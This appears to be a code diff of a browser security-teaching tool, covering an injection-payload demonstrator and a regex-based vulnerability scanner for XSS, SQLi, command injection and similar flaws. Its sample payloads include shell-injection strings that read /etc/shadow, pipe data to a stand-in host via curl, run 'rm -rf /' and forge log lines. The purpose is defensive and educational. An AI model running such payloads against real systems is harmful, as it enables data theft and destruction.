-      explain:'<b>Do not attempt to escape shell characters — bypass the shell entirely!</b> Metacharacters like <code>;</code>, <code>|</code>, <code>&amp;</code>, <code>$()</code>, and backticks execute arbitrary secondary commands. Use <code>execFile</code> or <code>spawn</code> with an argument array.',
-      code:`<span class="cm">// UNSAFE: command executed inside a shell</span>
+ shell:{
+  label:'Shell command execution',
+  desc:'Commands executed via system shells (exec, system, popen).',
+  placeholder:'report.txt; rm -rf /; echo',
+  payloads:[
+   {label:'Semicolon command chaining', val:'file.pdf; cat /etc/shadow'},
+   {label:'Pipe injection', val:'data.csv | curl -X POST http://evil.com -d @-'},
+   {label:'Backtick execution', val:'`reboot`'}
+  ],
+  before:'exec("convert ', after:' thumbnail.jpg")',
+  flagChars:[';','|','&','$','`','>','<','\n','\r','\\','(',')'],
+  safe: s => `execFile("convert", [${JSON.stringify(s)}, "thumbnail.jpg"])`,
+  explain:'<b>Do not attempt to escape shell characters — bypass the shell entirely!</b> Metacharacters like <code>;</code>, <code>|</code>, <code>&amp;</code>, <code>$()</code>, and backticks execute arbitrary secondary commands. Use <code>execFile</code> or <code>spawn</code> with an argument array.',
+  code:`<span class="cm">// UNSAFE: command executed inside a shell</span>
 exec(\`convert \${filename} thumbnail.jpg\`);
 
 <span class="cm">// SAFE: direct executable invocation without shell interpretation</span>
-execFile('convert', [filename, 'thumbnail.jpg']);`},
+execFile('convert', [filename, 'thumbnail.jpg']);`
+ },
 
-     logline:{
-      label:'Log line (Log injection / CRLF)',
-      desc:'User values recorded in application access or debug logs.',
-      placeholder:'alice\r\n[INFO] 2026-09-07 User admin authenticated successfully',
-      payloads:[
-       {label:'Fake authentication line', val:'guest\r\n[AUTH] 2026-09-07 User root authenticated successfully'},
-       {label:'Log defacement', val:'test\r\n\r\n*** SYSTEM CRITICAL FAILURE EMERGENCY ***'}
-      ],
-      before:'[INFO] Authentication attempt for: ', after:'',
-      flagChars:['\n','\r'],
-      safe: s => sanitizeLogLine(s),
-      explain:'<b>Application logs are trust boundaries.</b> Embedding line breaks in logged text lets attackers forge counterfeit log lines, obscuring security audits, tricking SIEM alerts, or masking malicious activity.',
-      code:`<span class="cm">// UNSAFE: newline injects fake log entry</span>
+ logline:{
+  label:'Log line (Log injection / CRLF)',
+  desc:'User values recorded in application access or debug logs.',
+  placeholder:'alice\r\n[INFO] 2026-09-07 User admin authenticated successfully',
+  payloads:[
+   {label:'Fake authentication line', val:'guest\r\n[AUTH] 2026-09-07 User root authenticated successfully'},
+   {label:'Log defacement', val:'test\r\n\r\n*** SYSTEM CRITICAL FAILURE EMERGENCY ***'}
+  ],
+  before:'[INFO] Authentication attempt for: ', after:'',
+  flagChars:['\n','\r'],
+  safe: s => sanitizeLogLine(s),
+  explain:'<b>Application logs are trust boundaries.</b> Embedding line breaks in logged text lets attackers forge counterfeit log lines, obscuring security audits, tricking SIEM alerts, or masking malicious activity.',
+  code:`<span class="cm">// UNSAFE: newline injects fake log entry</span>
 logger.info("Login attempt: " + username);
 
 <span class="cm">// SAFE: escape or strip line breaks prior to logging</span>
-logger.info("Login attempt: " + username.replace(/[\\r\\n]/g, '\\\\n'));`}
-    };
+logger.info("Login attempt: " + username.replace(/[\\r\\n]/g, '\\\\n'));`
+ }
+};
 
-    let currentCtx = 'htmlBody';
-    const $ = id => document.getElementById(id);
+let currentCtx = 'htmlBody';
+const $ = id => document.getElementById(id);
 
-    function buildNav(){
-     $('contexts').innerHTML = Object.entries(CTX).map(([k,c])=>
-       `<button class="ctxbtn${k===currentCtx?' active':''}" onclick="setCtx('${k}')">${c.label}</button>`).join('');
+function buildNav(){
+ $('contexts').innerHTML = Object.entries(CTX).map(([k,c])=>
+  `<button class="ctxbtn${k===currentCtx?' active':''}" onclick="setCtx('${k}')">${c.label}</button>`).join('');
+}
+
+function setCtx(k){
+ currentCtx = k;
+ $('raw').value = CTX[k].placeholder;
+ buildNav();
+ renderPayloadButtons();
+ render();
+}
+
+function renderPayloadButtons(){
+ const c = CTX[currentCtx];
+ const container = $('payloadList');
+ if(!c.payloads || !c.payloads.length){ container.innerHTML=''; return; }
+  container.innerHTML = `<span style="font-size:11px;color:var(--muted);align-self:center">Test Payloads:</span>`;
+  c.payloads.forEach(p => {
+   const button = document.createElement('button');
+   button.type = 'button';
+   button.className = 'action-btn';
+   button.textContent = p.label;
+   button.addEventListener('click', () => applyPayload(p.val));
+   container.appendChild(button);
+  });
+}
+
+function applyPayload(value){
+  $('raw').value = value;
+ render();
+}
+
+function clearInput(){
+ $('raw').value = '';
+ render();
+}
+
+function resetDefaultPayload(){
+ $('raw').value = CTX[currentCtx].placeholder;
+ render();
+}
+
+function render(){
+ const c = CTX[currentCtx], s = $('raw').value;
+ $('ctxDesc').textContent = c.desc;
+ $('statLen').textContent = [...s].length;
+ $('statFlag').textContent = [...s].filter(ch => c.flagChars.includes(ch)).length;
+
+ const box = $('unsafeOut');
+ box.innerHTML = '';
+ box.appendChild(document.createTextNode(c.before));
+ for(const ch of s){
+  if(c.flagChars.includes(ch)){
+   const sp = document.createElement('span');
+   sp.className = 'flag';
+   sp.textContent = (ch === '\n') ? '\\n' : (ch === '\r') ? '\\r' : (ch === '\t') ? '\\t' : ch;
+   box.appendChild(sp);
+  } else {
+   box.appendChild(document.createTextNode(ch));
+  }
+ }
+ box.appendChild(document.createTextNode(c.after));
+
+ const note = $('typeNote');
+ const noteText = c.note ? c.note(s) : null;
+ if(noteText){ note.style.display = 'block'; note.innerHTML = noteText; }
+ else { note.style.display = 'none'; }
+
+ $('safeOut').textContent = s ? c.safe(s) : '—';
+ $('explainOut').innerHTML = c.explain;
+ $('codeOut').innerHTML = c.code;
+}
+
+function copyText(id, btn){
+ const text = $(id).textContent;
+ const old = btn.textContent;
+ const done = (ok) => {
+  btn.textContent = ok ? '✓ Copied' : 'Failed';
+  showToast(ok ? 'Copied to clipboard!' : 'Copy failed');
+  setTimeout(()=> btn.textContent = old, 1400);
+ };
+ if(navigator.clipboard && navigator.clipboard.writeText){
+  navigator.clipboard.writeText(text).then(()=>done(true)).catch(()=>fallbackCopy(text,done));
+ } else {
+  fallbackCopy(text, done);
+ }
+}
+
+function fallbackCopy(text, done){
+ try{
+  const ta = document.createElement('textarea');
+  ta.value = text; ta.style.position = 'fixed'; ta.style.opacity = '0';
+  document.body.appendChild(ta); ta.focus(); ta.select();
+  const ok = document.execCommand('copy');
+  document.body.removeChild(ta);
+  done(ok);
+ }catch(e){ done(false); }
+}
+
+function goPage(id, btn){
+ document.querySelectorAll('.page').forEach(p => p.classList.remove('active'));
+ $(id).classList.add('active');
+ document.querySelectorAll('.navbtn').forEach(b => b.classList.remove('active'));
+ btn.classList.add('active');
+}
+
+/* ==================== EXPANDED SCANNER ENGINE (35+ RULES) ==================== */
+const RULES = [
+ /* HIGH SEVERITY */
+ {
+  id:'dom-innerhtml', sev:'high',
+  re:/\.innerHTML\s*=(?!=)/g,
+  title:'Unescaped DOM Sink (.innerHTML)',
+  cat:'XSS',
+  why:'Assigning unescaped user-controlled text directly to innerHTML parses HTML tags and executes embedded scripts.',
+  fix:'Use el.textContent for plain strings, or use a sanitizer library (DOMPurify.sanitize(input)) if markup is required.'
+ },
+ {
+  id:'dom-write', sev:'high',
+  re:/document\.write(ln)?\s*\(/g,
+  title:'Dangerous document.write() Sink',
+  cat:'XSS',
+  why:'document.write writes raw unsanitized HTML markup directly into the document stream.',
+  fix:'Use modern DOM creation APIs (document.createElement, el.textContent, appendChild).'
+ },
+ {
+  id:'eval-exec', sev:'high',
+  re:/\beval\s*\(/g,
+  title:'Dynamic Code Execution (eval)',
+  cat:'RCE',
+  why:'eval() evaluates arbitrary text strings as executable JavaScript. Any user-influenced parameter results in full RCE.',
+  fix:'Avoid dynamic evaluation completely. Use JSON.parse() for data serialization or typed parsers.'
+ },
+ {
+  id:'new-function', sev:'high',
+  re:/new\s+Function\s*\(/g,
+  title:'new Function() Dynamic Compilation',
+  cat:'RCE',
+  why:'Compiles dynamic strings into executable function bodies at runtime, behaving identically to eval().',
+  fix:'Refactor to use standard declared functions or mapping dictionaries.'
+ },
+ {
+  id:'node-shell-exec', sev:'high',
+   re:/child_process\.exec\s*\(|\bexec\s*\(\s*[`'"][^`'"]*\$\{/g,
+  title:'Command Injection (Node.js child_process.exec)',
+  cat:'Command Injection',
+  why:'exec() runs the string argument inside a system shell (/bin/sh or cmd.exe). Characters like ; | & ` spawn secondary attacker commands.',
+  fix:'Use execFile() or spawn() passing the command arguments in an array: execFile("prog", [arg1, arg2]).'
+ },
+ {
+  id:'python-shell', sev:'high',
+  re:/os\.(system|popen)\s*\(|subprocess\.(Popen|run|call)\s*\([^)]*shell\s*=\s*True/g,
+  title:'Command Injection (Python shell=True / os.system)',
+  cat:'Command Injection',
+  why:'os.system() and subprocess with shell=True delegate execution to the operating system shell.',
+  fix:'Set shell=False (the default) and pass arguments as a list: subprocess.run(["ls", "-la", path]).'
+ },
+ {
+  id:'php-shell', sev:'high',
+  re:/\b(system|shell_exec|passthru|exec|popen|proc_open)\s*\([^)]*\$/g,
+  title:'Command Injection (PHP Shell Execution)',
+  cat:'Command Injection',
+  why:'Passing unescaped PHP variables into command functions allows arbitrary terminal command injection.',
+  fix:'Use escapeshellarg() or escapeshellcmd(), or preferably use native PHP file and network APIs.'
+ },
+ {
+  id:'sql-concat-js', sev:'high',
+  re:/(SELECT|INSERT|UPDATE|DELETE)[^;]{0,120}['"]\s*\+\s*(\w|req\.)/gi,
+  title:'SQL Injection via String Concatenation',
+  cat:'SQLi',
+  why:'Direct string concatenation allows attackers to inject SQL syntax keywords, bypassing authentication or dumping database contents.',
+  fix:'Use parameterized queries or prepared statements: db.query("SELECT * FROM users WHERE id = ?", [id]).'
+ },
+ {
+  id:'sql-python-fstring', sev:'high',
+  re:/execute\s*\(\s*f['"][^'"]*(SELECT|INSERT|UPDATE|DELETE)|execute\s*\(\s*['"][^'"]*(SELECT|INSERT|UPDATE|DELETE)[^'"]*%s['"]\s*%/gi,
+  title:'SQL Injection in Python (f-string / % format)',
+  cat:'SQLi',
+  why:'Formatting SQL queries using Python f-strings or % interpolation bypasses DB-API parameter isolation.',
+  fix:'Pass parameters as a tuple in the execute method: cursor.execute("SELECT * FROM users WHERE id = %s", (user_id,)).'
+ },
+ {
+  id:'python-pickle', sev:'high',
+  re:/pickle\.loads?\s*\(/g,
+  title:'Insecure Deserialization (Python pickle)',
+  cat:'Deserialization',
+  why:'Python pickle can construct arbitrary objects during unpickling via __reduce__, allowing immediate arbitrary code execution.',
+  fix:'Never unpickle data from untrusted sources. Use JSON, Protocol Buffers, or cryptographically signed tokens.'
+ },
+ {
+  id:'php-unserialize', sev:'high',
+  re:/\bunserialize\s*\(/g,
+  title:'Insecure Deserialization (PHP unserialize)',
+  cat:'Deserialization',
+  why:'Unserializing untrusted objects invokes PHP magic methods (__wakeup, __destruct), triggering POP gadget chains.',
+  fix:'Use json_decode() for data exchange, or specify allowed_classes => false.'
+ },
+ {
+  id:'java-deserialization', sev:'high',
+  re:/ObjectInputStream[\s\S]{0,80}?readObject\s*\(/g,
+  title:'Insecure Native Deserialization (Java readObject)',
+  cat:'Deserialization',
+  why:'Native Java deserialization triggers gadget chains (e.g. Commons Collections) leading to remote code execution.',
+  fix:'Avoid ObjectInputStream on untrusted data. Use Jackson/Gson with strict typing or SerialFilter allowlists.'
+ },
+ {
+  id:'jwt-none-algo', sev:'high',
+  re:/algorithms?\s*[:=]\s*\[?\s*['"]none['"]/gi,
+  title:'JWT "none" Algorithm Accepted',
+  cat:'Authentication',
+  why:'Allowing the "none" algorithm allows an attacker to forge unsigned tokens with arbitrary claims.',
+  fix:'Enforce strict algorithm allowlists (e.g. algorithms: ["RS256"] or ["HS256"]).'
+ },
+ {
+  id:'hardcoded-private-key', sev:'high',
+  re:/-----BEGIN (RSA |EC |DSA |OPENSSH )?PRIVATE KEY-----/g,
+  title:'Hardcoded Cryptographic Private Key',
+  cat:'Credentials',
+  why:'Private keys committed to source code can be extracted and used to decrypt traffic or impersonate servers.',
+  fix:'Store keys in a KMS (Key Management Service) or load via environment variables at runtime.'
+ },
+ {
+  id:'tls-verify-disabled', sev:'high',
+  re:/rejectUnauthorized\s*:\s*false|verify\s*=\s*False|CURLOPT_SSL_VERIFYPEER\s*,\s*false/g,
+  title:'TLS / SSL Certificate Verification Disabled',
+  cat:'Network Security',
+  why:'Disabling certificate validation enables Man-in-the-Middle (MITM) attacks and credential theft.',
+  fix:'Enable strict TLS verification; import valid enterprise or CA certificates rather than disabling checks.'
+ },
+ {
+  id:'ssti-flask', sev:'high',
+  re:/render_template_string\s*\([^)]*\+/g,
+  title:'Server-Side Template Injection (SSTI)',
+  cat:'SSTI',
+  why:'Concatenating input into render_template_string allows template sandbox escapes (Jinja2/Twig/Mako) and RCE.',
+  fix:'Pass user input as contextual template arguments: render_template_string("Hello {{ name }}", name=name).'
+ },
+
+ /* MEDIUM SEVERITY */
+ {
+  id:'path-traversal-fs', sev:'medium',
+  re:/(fs\.readFile|fs\.createReadStream|open)\s*\(\s*(req\.|request\.args|path\.join\([^)]*req\.)/g,
+  title:'Unvalidated File Read (Path Traversal Risk)',
+  cat:'Path Traversal',
+  why:'Reading files using paths provided by client requests may allow reading system files (/etc/passwd, .env).',
+  fix:'Validate against an allowlist, use path.basename(), and verify resolved path starts with the base root.'
+ },
+ {
+  id:'yaml-unsafe-load', sev:'medium',
+  re:/yaml\.load\s*\((?!.*Loader\s*=\s*yaml\.SafeLoader)/g,
+  title:'yaml.load() without SafeLoader',
+  cat:'Deserialization',
+  why:'PyYAML default loader can instantiate arbitrary Python objects defined in the YAML document.',
+  fix:'Use yaml.safe_load(data) instead.'
+ },
+ {
+  id:'weak-hash-md5-sha1', sev:'medium',
+  re:/createHash\(\s*['"](md5|sha1)['"]\s*\)|hashlib\.(md5|sha1)\s*\(/g,
+  title:'Cryptographically Weak Hash (MD5 / SHA1)',
+  cat:'Cryptography',
+  why:'MD5 and SHA-1 suffer from collision and pre-image attacks. They are completely broken for password storage.',
+  fix:'Use SHA-256/SHA-512 for data signatures, and Argon2id, bcrypt, or scrypt for passwords.'
+ },
+ {
+  id:'deprecated-cipher', sev:'medium',
+  re:/crypto\.createCipher\s*\(/g,
+  title:'Deprecated crypto.createCipher()',
+  cat:'Cryptography',
+  why:'createCipher derives keys and IVs weakly from passphrases without salt, making ciphertexts vulnerable.',
+  fix:'Use crypto.createCipheriv() with a cryptographically generated 256-bit key and random 12-byte IV.'
+ },
+ {
+  id:'hardcoded-secret', sev:'medium',
+  re:/(api[_-]?key|secret|password|token)\s*[:=]\s*['"][A-Za-z0-9\-_]{12,}['"]/gi,
+  title:'Possible Hardcoded Secret or Token',
+  cat:'Credentials',
+  why:'Hardcoded credentials in repositories persist in version control history and cannot be safely rotated.',
+  fix:'Store secrets in environment variables (.env) or a secret manager (HashiCorp Vault, AWS Secrets Manager).'
+ },
+ {
+  id:'react-danger-html', sev:'medium',
+  re:/dangerouslySetInnerHTML/g,
+  title:'React dangerouslySetInnerHTML Used',
+  cat:'XSS',
+  why:'Explicitly disables React automatic HTML escaping, allowing injected raw markup to execute.',
+  fix:'Render as plain text where possible, or sanitize the HTML with a vetted library (e.g. DOMPurify) immediately before use.'
+ },
+ {
+  id:'cors-wildcard-origin', sev:'medium',
+  re:/Access-Control-Allow-Origin['"]?\s*[:=]\s*['"]?\*/g,
+  title:'CORS Wildcard Access-Control-Allow-Origin: *',
+  cat:'CORS',
+  why:'A wildcard origin allows any third-party website to make AJAX requests and read sensitive response payloads.',
+  fix:'Validate and echo back a verified list of trusted origins.'
+ },
+ {
+  id:'ssrf-requests', sev:'medium',
+  re:/(fetch|axios\.\w+|requests\.(get|post)|urllib\.request\.urlopen)\s*\(\s*[`'"]?\s*\$?\{?\s*(req\.|request\.)/g,
+  title:'Potential Server-Side Request Forgery (SSRF)',
+  cat:'SSRF',
+  why:'Allowing the server to fetch URLs specified by untrusted users enables attacking internal services (127.0.0.1, 169.254.169.254).',
+  fix:'Enforce an allowlist of permitted hostnames and validate that resolved IP addresses do not fall in private CIDR blocks.'
+ },
+ {
+  id:'open-redirect', sev:'medium',
+  re:/(res\.redirect|redirect)\s*\(\s*(req\.(query|body|params)|request\.(GET|args))/g,
+  title:'Unvalidated Open Redirect',
+  cat:'Open Redirect',
+  why:'Redirecting users to URLs provided directly in query parameters facilitates convincing phishing attacks.',
+  fix:'Only redirect to relative local paths (starting with /) or validate against a strict domain whitelist.'
+ },
+ {
+  id:'redos-exponential', sev:'medium',
+  re:/\(([^()]{1,30})[+*]\)[+*]/g,
+  title:'Catastrophic Backtracking Pattern (ReDoS)',
+  cat:'ReDoS',
+  why:'Nested quantifiers like (a+)+ or (x*)* cause exponential backtracking steps when evaluated against near-matching payloads.',
+  fix:'Flatten regular expressions, avoid overlapping repeated groups, or enforce input length limits before matching.'
+ },
+ {
+  id:'prototype-pollution', sev:'medium',
+  re:/__proto__|constructor\.prototype/g,
+  title:'Potential Prototype Pollution Pattern',
+  cat:'Prototype Pollution',
+  why:'Modifying Object.prototype via __proto__ changes attributes across all JavaScript objects in the runtime.',
+  fix:'Use Object.create(null), freeze object prototypes, or validate that keys do not contain "__proto__" or "constructor".'
+ },
+ {
+  id:'client-cookie-set', sev:'medium',
+  re:/document\.cookie\s*=/g,
+  title:'Client-Side Cookie Modification (document.cookie)',
+  cat:'Session',
+  why:'Cookies written via client-side JavaScript cannot have the HttpOnly flag, leaving them vulnerable to XSS theft.',
+  fix:'Issue session tokens and auth cookies from server HTTP response headers with HttpOnly, Secure, and SameSite=Lax/Strict.'
+ },
+
+ /* LOW SEVERITY */
+ {
+  id:'template-autoescape-off', sev:'low',
+  re:/\|\s*safe\b|autoescape\s+false|<%-/g,
+  title:'Template Auto-Escaping Bypassed',
+  cat:'XSS',
+  why:'Manually applying filters like |safe or using <%- in EJS opts out of framework automatic XSS protection.',
+  fix:'Ensure data passed with the safe filter has been independently vetted or strictly contains sanitized markup.'
+ },
+ {
+  id:'insecure-random', sev:'low',
+  re:/Math\.random\s*\(\s*\)|random\.random\s*\(/g,
+  title:'Non-Cryptographic PRNG (Math.random)',
+  cat:'Weak PRNG',
+  why:'Standard pseudorandom generators are deterministic and predictable. Unsuitable for tokens, nonces, or reset keys.',
+  fix:'Use window.crypto.getRandomValues() in the browser, crypto.randomBytes() in Node.js, or secrets in Python.'
+ },
+ {
+  id:'csrf-protection-disabled', sev:'low',
+  re:/@csrf_exempt|csrf\s*:\s*false/g,
+  title:'CSRF Protection Explicitly Disabled',
+  cat:'CSRF',
+  why:'Bypassing CSRF verification allows third-party websites to perform state-changing operations on behalf of authenticated users.',
+  fix:'Require CSRF tokens on all POST/PUT/DELETE requests or enforce strict SameSite cookies.'
+ }
+];
+
+const SEV_WEIGHT = { high: 3, medium: 2, low: 1 };
+
+ const MAX_SCAN_BYTES = 2 * 1024 * 1024;
+ const HISTORY_KEY = 'sanitize_scan_history_v1';
+ const PREFS_KEY = 'sanitize_scanner_preferences_v1';
+ let allFindings = [];
+ let currentFindings = [];
+ let activeFilter = 'all';
+ let scanTimer = null;
+ let scanSequence = 0;
+ let scanWorker = null;
+ let scanSourceName = 'Pasted code';
+ let ignoredRules = new Set();
+ let ignoredLocations = new Set();
+ let reviewedLocations = new Set();
+ let scanHistory = [];
+
+ function loadScannerState(){
+  try{
+   const prefs = JSON.parse(localStorage.getItem(PREFS_KEY) || '{}');
+   ignoredRules = new Set(Array.isArray(prefs.rules) ? prefs.rules : []);
+   ignoredLocations = new Set(Array.isArray(prefs.locations) ? prefs.locations : []);
+   reviewedLocations = new Set(Array.isArray(prefs.reviewed) ? prefs.reviewed : []);
+   const history = JSON.parse(localStorage.getItem(HISTORY_KEY) || '[]');
+   scanHistory = Array.isArray(history) ? history.slice(0,10) : [];
+  }catch(e){
+   ignoredRules = new Set();
+   ignoredLocations = new Set();
+   reviewedLocations = new Set();
+   scanHistory = [];
+  }
+ }
+
+ function saveScannerPreferences(){
+  try{
+   localStorage.setItem(PREFS_KEY, JSON.stringify({
+    rules:[...ignoredRules],
+    locations:[...ignoredLocations],
+    reviewed:[...reviewedLocations]
+   }));
+  }catch(e){}
+ }
+
+ function saveHistoryState(){
+  try{ localStorage.setItem(HISTORY_KEY, JSON.stringify(scanHistory.slice(0,10))); }catch(e){}
+ }
+
+ function findingKey(f){
+  return `${f.id}:${f.line}:${f.matchedText || ''}`;
+ }
+
+ function visibleFindings(){
+  return allFindings.filter(f => !ignoredRules.has(f.id) && !ignoredLocations.has(findingKey(f)));
+ }
+
+ function updateScanCounts(){
+  const high = currentFindings.filter(f=>f.sev==='high').length;
+  const med = currentFindings.filter(f=>f.sev==='medium').length;
+  const low = currentFindings.filter(f=>f.sev==='low').length;
+  $('scanCount').textContent = currentFindings.length;
+  $('scanHighCount').textContent = high;
+  $('scanMedCount').textContent = med;
+  $('scanLowCount').textContent = low;
+ }
+
+ function setScanStatus(message){
+  const status = $('scanStatus');
+  if(status) status.textContent = message || '';
+ }
+
+ function scanTextSync(text){
+  const lines = text.split('\n');
+  const findings = [];
+  RULES.forEach(rule => {
+   const flags = rule.re.flags.includes('g') ? rule.re.flags : rule.re.flags + 'g';
+   let re;
+   try{ re = new RegExp(rule.re.source, flags); }catch(e){ return; }
+   let m;
+   let guard = 0;
+   while((m = re.exec(text))){
+    const matchIdx = m.index;
+    findings.push({
+     ...rule,
+     line: text.slice(0, matchIdx).split('\n').length,
+     matchedText: m[0],
+     codeSnippet: lines[text.slice(0, matchIdx).split('\n').length - 1] || ''
+    });
+    if(m[0].length === 0) re.lastIndex++;
+    if(++guard > 500) break;
+   }
+  });
+  return findings.sort((a,b) => SEV_WEIGHT[b.sev] - SEV_WEIGHT[a.sev] || a.line - b.line);
+ }
+
+ function createScanWorker(){
+  if(!window.Worker || !window.Blob || !window.URL) return null;
+  const workerRules = RULES.map(rule => ({
+   id:rule.id, sev:rule.sev, title:rule.title, cat:rule.cat, why:rule.why, fix:rule.fix,
+   source:rule.re.source, flags:rule.re.flags
+  }));
+  const workerSource = [
+   'const RULES = ', JSON.stringify(workerRules), ';',
+   'const WEIGHT = ', JSON.stringify(SEV_WEIGHT), ';',
+   'self.onmessage = function(event){',
+   ' const text = event.data.text, token = event.data.token, lines = text.split("\\n"), findings = [];',
+   ' RULES.forEach(function(rule){',
+   '  let re; try { re = new RegExp(rule.source, rule.flags.includes("g") ? rule.flags : rule.flags + "g"); } catch(e) { return; }',
+   '  let m, guard = 0;',
+   '  while((m = re.exec(text))){',
+   '   const matchIdx = m.index, lineNo = text.slice(0, matchIdx).split("\\n").length;',
+   '   findings.push({id:rule.id, sev:rule.sev, title:rule.title, cat:rule.cat, why:rule.why, fix:rule.fix, line:lineNo, matchedText:m[0], codeSnippet:lines[lineNo - 1] || ""});',
+   '   if(m[0].length === 0) re.lastIndex++;',
+   '   if(++guard > 500) break;',
+   '  }',
+   ' });',
+   ' findings.sort(function(a,b){ return WEIGHT[b.sev] - WEIGHT[a.sev] || a.line - b.line; });',
+   ' self.postMessage({token:token, findings:findings});',
+   '};'
+  ].join('');
+  try{
+   const url = URL.createObjectURL(new Blob([workerSource], {type:'application/javascript'}));
+   const worker = new Worker(url);
+   worker._url = url;
+   worker.onmessage = event => {
+    if(event.data.token !== scanSequence) return;
+    handleScanResult(event.data.findings, true);
+   };
+   worker.onerror = () => {
+    if(scanWorker === worker){
+     scanWorker.terminate();
+     URL.revokeObjectURL(worker._url);
+     scanWorker = null;
+     handleScanResult(scanTextSync($('scanIn').value), false);
     }
+   };
+   return worker;
+  }catch(e){ return null; }
+ }
 
-    function setCtx(k){
-     currentCtx = k;
-     $('raw').value = CTX[k].placeholder;
-     buildNav();
-     renderPayloadButtons();
-     render();
-    }
+ function handleScanResult(findings, usedWorker){
+  allFindings = findings || [];
+  currentFindings = visibleFindings();
+  updateScanCounts();
+  renderFindings();
+  setScanStatus(`Scanned ${$('scanIn').value.length.toLocaleString()} characters${usedWorker ? ' in the background' : ''}.`);
+ }
 
-    function renderPayloadButtons(){
-     const c = CTX[currentCtx];
-     const container = $('payloadList');
-     if(!c.payloads || !c.payloads.length){ container.innerHTML=''; return; }
-      container.innerHTML = `<span style="font-size:11px;color:var(--muted);align-self:center">Test Payloads:</span>`;
-      c.payloads.forEach(p => {
-       const button = document.createElement('button');
-       button.type = 'button';
-       button.className = 'action-btn';
-       button.textContent = p.label;
-       button.addEventListener('click', () => applyPayload(p.val));
-       container.appendChild(button);
-      });
-    }
+ function scan(){
+  const text = $('scanIn').value;
+  const token = ++scanSequence;
+  if(!text.trim()){
+   allFindings = [];
+   currentFindings = [];
+   updateScanCounts();
+   $('scanResults').innerHTML = '';
+   setScanStatus('');
+   return;
+  }
+  if(new Blob([text]).size > MAX_SCAN_BYTES){
+   allFindings = [];
+   currentFindings = [];
+   updateScanCounts();
+   $('scanResults').innerHTML = '<div class="findcard" style="color:var(--danger);text-align:center;padding:24px">This file is larger than 2 MB. Please scan a smaller file to keep mobile browsers responsive.</div>';
+   setScanStatus('Scan stopped: 2 MB limit reached.');
+   return;
+  }
+  setScanStatus('Scanning locally…');
+  if(!scanWorker) scanWorker = createScanWorker();
+  if(scanWorker){
+   scanWorker.postMessage({text, token});
+  }else{
+   handleScanResult(scanTextSync(text), false);
+  }
+ }
 
-    function applyPayload(value){
-     $('raw').value = value;
-     render();
-    }
+ function scheduleScan(){
+  clearTimeout(scanTimer);
+  scanTimer = setTimeout(scan, 180);
+ }
 
-    function clearInput(){
-     $('raw').value = '';
-     render();
-    }
+ function handleSourceFile(file){
+  if(!file) return;
+  if(file.size > MAX_SCAN_BYTES){
+   showToast('File is larger than 2 MB');
+   setScanStatus('Choose a file smaller than 2 MB.');
+   return;
+  }
+  const reader = new FileReader();
+  setScanStatus(`Reading ${file.name}…`);
+  reader.onload = () => {
+   $('scanIn').value = String(reader.result || '');
+   scanSourceName = file.name;
+   scan();
+  };
+  reader.onerror = () => setScanStatus('Could not read this file.');
+  reader.readAsText(file);
+ }
 
-    function resetDefaultPayload(){
-     $('raw').value = CTX[currentCtx].placeholder;
-     render();
-    }
+ function loadSourceFile(event){
+  handleSourceFile(event.target.files && event.target.files[0]);
+ }
 
-    function render(){
-     const c = CTX[currentCtx], s = $('raw').value;
-     $('ctxDesc').textContent = c.desc;
-     $('statLen').textContent = [...s].length;
-     $('statFlag').textContent = [...s].filter(ch => c.flagChars.includes(ch)).length;
+ function initFileDrop(){
+  const drop = $('fileDrop');
+  if(!drop) return;
+  ['dragenter','dragover'].forEach(name => drop.addEventListener(name, event => {
+   event.preventDefault();
+   drop.classList.add('dragover');
+  }));
+  ['dragleave','drop'].forEach(name => drop.addEventListener(name, event => {
+   event.preventDefault();
+   drop.classList.remove('dragover');
+  }));
+  drop.addEventListener('drop', event => handleSourceFile(event.dataTransfer.files && event.dataTransfer.files[0]));
+ }
 
-     const box = $('unsafeOut');
-     box.innerHTML = '';
-     box.appendChild(document.createTextNode(c.before));
-     for(const ch of s){
-      if(c.flagChars.includes(ch)){
-       const sp = document.createElement('span');
-       sp.className = 'flag';
-       sp.textContent = (ch === '\n') ? '\\n' : (ch === '\r') ? '\\r' : (ch === '\t') ? '\\t' : ch;
-       box.appendChild(sp);
-      } else {
-       box.appendChild(document.createTextNode(ch));
-      }
-     }
-     box.appendChild(document.createTextNode(c.after));
+ function filterFindings(sev, btn){
+  activeFilter = sev;
+  document.querySelectorAll('.filter-tab').forEach(t=>t.classList.remove('active'));
+  btn.classList.add('active');
+  renderFindings();
+ }
 
-     const note = $('typeNote');
-     const noteText = c.note ? c.note(s) : null;
-     if(noteText){ note.style.display = 'block'; note.innerHTML = noteText; }
-     else { note.style.display = 'none'; }
+ function focusFinding(index){
+  const f = allFindings[index];
+  const input = $('scanIn');
+  if(!f || !input) return;
+  const text = input.value;
+  const linesBefore = text.split('\n').slice(0, f.line - 1);
+  const lineStart = linesBefore.reduce((total, line) => total + line.length + 1, 0);
+  const matchStart = f.matchedText ? text.indexOf(f.matchedText, lineStart) : -1;
+  const start = matchStart >= lineStart && matchStart < text.indexOf('\n', lineStart) + 1 ? matchStart : lineStart;
+  input.focus();
+  input.setSelectionRange(start, Math.min(text.length, start + (f.matchedText || '').length));
+  const lineHeight = parseFloat(getComputedStyle(input).lineHeight) || 20;
+  input.scrollTop = Math.max(0, (f.line - 2) * lineHeight);
+ }
 
-     $('safeOut').textContent = s ? c.safe(s) : '—';
-     $('explainOut').innerHTML = c.explain;
-     $('codeOut').innerHTML = c.code;
-    }
+ function ignoreRule(index){
+  const f = allFindings[index];
+  if(!f) return;
+  ignoredRules.add(f.id);
+  saveScannerPreferences();
+  currentFindings = visibleFindings();
+  updateScanCounts();
+  renderFindings();
+  showToast(`Ignored rule: ${f.id}`);
+ }
 
-    function copyText(id, btn){
-     const text = $(id).textContent;
-     const old = btn.textContent;
-     const done = (ok) => {
-      btn.textContent = ok ? '✓ Copied' : 'Failed';
-      showToast(ok ? 'Copied to clipboard!' : 'Copy failed');
-      setTimeout(()=> btn.textContent = old, 1400);
-     };
-     if(navigator.clipboard && navigator.clipboard.writeText){
-      navigator.clipboard.writeText(text).then(()=>done(true)).catch(()=>fallbackCopy(text,done));
-     } else {
-      fallbackCopy(text, done);
-     }
-    }
+ function ignoreFinding(index){
+  const f = allFindings[index];
+  if(!f) return;
+  ignoredLocations.add(findingKey(f));
+  saveScannerPreferences();
+  currentFindings = visibleFindings();
+  updateScanCounts();
+  renderFindings();
+  showToast('Ignored this finding location');
+ }
 
-    function fallbackCopy(text, done){
-     try{
-      const ta = document.createElement('textarea');
-      ta.value = text; ta.style.position = 'fixed'; ta.style.opacity = '0';
